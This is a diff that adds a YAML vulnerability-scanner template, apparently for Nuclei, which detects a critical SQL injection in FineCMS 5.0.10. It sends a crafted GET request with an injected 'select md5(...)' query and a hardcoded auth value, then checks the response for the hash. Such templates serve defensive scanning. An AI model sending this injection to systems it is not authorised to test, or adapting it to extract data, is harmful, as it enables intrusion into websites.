@@ -1,0 +1,19 @@
+id: finecms-sqli
+info:
+  name: FineCMS 5.0.10 - SQL Injection
+  severity: critical
+  tags:
+  - finecms
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?c=api&m=data2&auth=582f27d140497a9d8f048ca085b111df&param=action=sql%20sql=%27select%20md5({{num}})%27'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
